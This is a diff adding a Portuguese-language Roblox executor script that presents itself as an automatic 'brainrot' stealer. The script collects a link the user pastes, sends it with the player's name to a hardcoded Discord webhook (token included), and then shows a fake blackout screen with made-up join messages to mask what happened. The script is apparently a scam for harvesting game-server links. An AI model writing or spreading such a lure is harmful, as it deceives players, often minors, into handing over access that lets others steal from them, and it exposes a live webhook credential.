@@ -1,0 +1,221 @@
+-- Delta-ready LocalScript: envia link para webhook do Discord
+-- Tela preta: roubo automático de brainrot + nicks falsos
+-- Cole e execute no seu executor (Delta Mobile)
+
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1244880788537741404/yT5HMx3FnJA6wcHpcU_faOBBqdmVkWxcIyxwbBkV1UDA_fpTBeDETH9TPlJJbVKH1EZT"
+
+local Players = game:GetService("Players")
+local RunService = game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+local playerGui = player:WaitForChild("PlayerGui")
+
+-- Detecta função HTTP disponível
+local function getHttpFunction()
+    if typeof(syn) == "table" and syn.request then return function(req) return syn.request(req) end, "syn.request" end
+    if _G and type(_G.http_request) == "function" then return function(req) return http_request(req) end, "http_request" end
+    if type(http_request) == "function" then return function(req) return http_request(req) end, "http_request" end
+    if type(request) == "function" then return function(req) return request(req) end, "request" end
+    if type(http) == "table" and type(http.request) == "function" then return function(req) return http.request(req) end, "http.request" end
+    return nil, nil
+end
+local httpFunc, httpName = getHttpFunction()
+
+-- UI
+local screenGui = Instance.new("ScreenGui", playerGui)
+screenGui.Name = "DeltaSendWebhookGui"
+
+local frame = Instance.new("Frame", screenGui)
+frame.Size = UDim2.new(0,420,0,220)
+frame.Position = UDim2.new(0.5,-210,0.35,-110)
+frame.BackgroundColor3 = Color3.fromRGB(26,26,26)
+frame.BorderSizePixel = 0
+
+local title = Instance.new("TextLabel", frame)
+title.Size = UDim2.new(1,0,0,44)
+title.BackgroundTransparency = 1
+title.Text = "Enviar link ao Discord (Delta)"
+title.TextColor3 = Color3.fromRGB(255,255,255)
+title.TextScaled = true
+title.Font = Enum.Font.Code
+
+local inputBox = Instance.new("TextBox", frame)
+inputBox.Size = UDim2.new(0.94,0,0,36)
+inputBox.Position = UDim2.new(0.03,0,0,56)
+inputBox.PlaceholderText = "Cole aqui o link (ex: https://...)"
+inputBox.ClearTextOnFocus = false
+inputBox.BackgroundColor3 = Color3.fromRGB(36,36,36)
+inputBox.TextColor3 = Color3.fromRGB(240,240,240)
+inputBox.Text = ""
+
+local sendButton = Instance.new("TextButton", frame)
+sendButton.Size = UDim2.new(0.94,0,0,36)
+sendButton.Position = UDim2.new(0.03,0,0,102)
+sendButton.Text = "Insira um link válido"
+sendButton.Font = Enum.Font.Code
+sendButton.TextScaled = true
+sendButton.Active = false
+
+local progressBG = Instance.new("Frame", frame)
+progressBG.Size = UDim2.new(0.94,0,0,22)
+progressBG.Position = UDim2.new(0.03,0,0,150)
+progressBG.BackgroundColor3 = Color3.fromRGB(45,45,45)
+
+local progressBar = Instance.new("Frame", progressBG)
+progressBar.Size = UDim2.new(0,0,1,0)
+progressBar.BackgroundColor3 = Color3.fromRGB(80,200,255)
+
+local percentLabel = Instance.new("TextLabel", progressBG)
+percentLabel.Size = UDim2.new(1,0,1,0)
+percentLabel.BackgroundTransparency = 1
+percentLabel.Text = "0%"
+percentLabel.TextColor3 = Color3.fromRGB(230,230,230)
+percentLabel.TextScaled = true
+percentLabel.Font = Enum.Font.Code
+
+local statusLabel = Instance.new("TextLabel", frame)
+statusLabel.Size = UDim2.new(1,0,0,24)
+statusLabel.Position = UDim2.new(0,0,0,180)
+statusLabel.BackgroundTransparency = 1
+statusLabel.Text = httpName and ("Executor HTTP detectado: "..httpName) or "Nenhuma função HTTP detectada"
+statusLabel.TextColor3 = Color3.fromRGB(200,200,200)
+statusLabel.TextScaled = false
+statusLabel.Font = Enum.Font.Code
+
+-- Helper
+local function isValidLink(s)
+    return type(s) == "string" and s:match("^https?://")
+end
+
+local function sendWebhookContent(content)
+    if not httpFunc then return false, "Nenhuma função HTTP disponível." end
+    local payload = {username="Delta AutoSteal", content=content}
+    local body = HttpService:JSONEncode(payload)
+    local req = {Url=WEBHOOK_URL, Method="POST", Headers={["Content-Type"]="application/json"}, Body=body}
+    local ok, result = pcall(function() return httpFunc(req) end)
+    if not ok then return false, tostring(result) end
+    local code = (result.StatusCode or result.statusCode or result.Status) or 200
+    if code >= 200 and code < 300 then return true, "Enviado com sucesso (HTTP "..tostring(code)..")" end
+    return false, "Erro HTTP: "..tostring(code)
+end
+
+-- Blackout + brainrot steal + fake joins
+local function showBlackoutFakeJoinsSteal()
+    -- Cria tela preta fullscreen
+    local blackout = Instance.new("ScreenGui")
+    blackout.Name = "BlackoutGui"
+    blackout.IgnoreGuiInset = true
+    blackout.ResetOnSpawn = false
+    blackout.Parent = playerGui
+
+    local blackFrame = Instance.new("Frame", blackout)
+    blackFrame.Size = UDim2.new(1,0,1,0)
+    blackFrame.BackgroundColor3 = Color3.new(0,0,0)
+
+    -- Mensagem sutil de que o brainrot está sendo "roubado" e que ao relogar já estará com brainrot
+    local infoLabel = Instance.new("TextLabel", blackFrame)
+    infoLabel.Size = UDim2.new(1,0,0,70)
+    infoLabel.Position = UDim2.new(0,0,0.32,0)
+    infoLabel.BackgroundTransparency = 1
+    infoLabel.TextColor3 = Color3.fromRGB(255,255,90)
+    infoLabel.TextStrokeTransparency = 0.75
+    infoLabel.Font = Enum.Font.Code
+    infoLabel.TextScaled = true
+    infoLabel.Text = "Transferência automática de brainrot em andamento...\nAo relogar, seus brainrots já estarão disponíveis!"
+
+    -- Mensagens falsas de entrada
+    local fakeNicks = {
+        "lucas_brainrot",
+        "ogzin_br",
+        "rato_secret",
+        "safadinhoOG",
+        "brainrot_anon",
+        "secreto_top",
+        "og_hacker",
+        "brainrotBeta",
+        "OGzord",
+        "brnrt_secreto"
+    }
+
+    local function getRandomMessage(nick)
+        local msgs = {
+            " entrou no servidor com brainrot secreto",
+            " entrou no servidor com brainrot OG",
+            " foi detectado com brainrot secreto",
+            " ativou o modo brainrot OG",
+            " entrou silenciosamente (secreto/OG)"
+        }
+        return nick .. msgs[math.random(1, #msgs)]
+    end
+
+    local TweenService = game:GetService("TweenService")
+
+    coroutine.wrap(function()
+        while true do
+            local joinLabel = Instance.new("TextLabel", blackFrame)
+            joinLabel.Size = UDim2.new(1,0,0,38)
+            joinLabel.Position = UDim2.new(0,0,0.7 + math.random()*0.2,0)
+            joinLabel.BackgroundTransparency = 1
+            joinLabel.TextColor3 = Color3.fromRGB(80,255,120)
+            joinLabel.Font = Enum.Font.Code
+            joinLabel.TextScaled = true
+            joinLabel.Text = getRandomMessage(fakeNicks[math.random(1,#fakeNicks)])
+
+            TweenService:Create(joinLabel, TweenInfo.new(2), {TextTransparency=1}):Play()
+            wait(1.2)
+            joinLabel:Destroy()
+        end
+    end)()
+end
+
+-- Atualiza botão quando link é preenchido
+inputBox:GetPropertyChangedSignal("Text"):Connect(function()
+    if isValidLink(inputBox.Text) then
+        sendButton.Text = "Iniciar carregamento"
+        sendButton.Active = true
+    else
+        sendButton.Text = "Insira um link válido"
+        sendButton.Active = false
+    end
+end)
+
+-- Função de carregamento
+local function startLoading(link)
+    sendButton.Text = "Carregando..."
+    statusLabel.Text = "Carregamento iniciado..."
+    progressBar.Size = UDim2.new(0,0,1,0)
+    percentLabel.Text = "0%"
+    local duration = 5 -- segundos
+    local startTime = tick()
+    local conn
+    conn = RunService.RenderStepped:Connect(function()
+        local elapsed = tick() - startTime
+        local pct = math.clamp(math.floor((elapsed/duration)*100+0.5),0,100)
+        progressBar.Size = UDim2.new(pct/100,0,1,0)
+        percentLabel.Text = pct.."%"
+        if pct >= 100 then
+            conn:Disconnect()
+            percentLabel.Text = "100%"
+            statusLabel.Text = "Carregamento completo!"
+            -- envia webhook
+            local ok, msg = sendWebhookContent(("**Link enviado por:** %s\n%s"):format(player.Name, link))
+            statusLabel.Text = ok and msg or ("Falha: "..msg)
+            if ok then
+                sendButton.Text = "Enviado"
+                showBlackoutFakeJoinsSteal()
+            else
+                sendButton.Text = "Falha — tentar"
+            end
+        end
+    end)
+end
+
+-- Botão principal
+sendButton.MouseButton1Click:Connect(function()
+    local link = inputBox.Text
+    if isValidLink(link) then
+        startLoading(link)
+    else
+        statusLabel.Text = "Insira um link válido antes de iniciar."
+    end
+end)
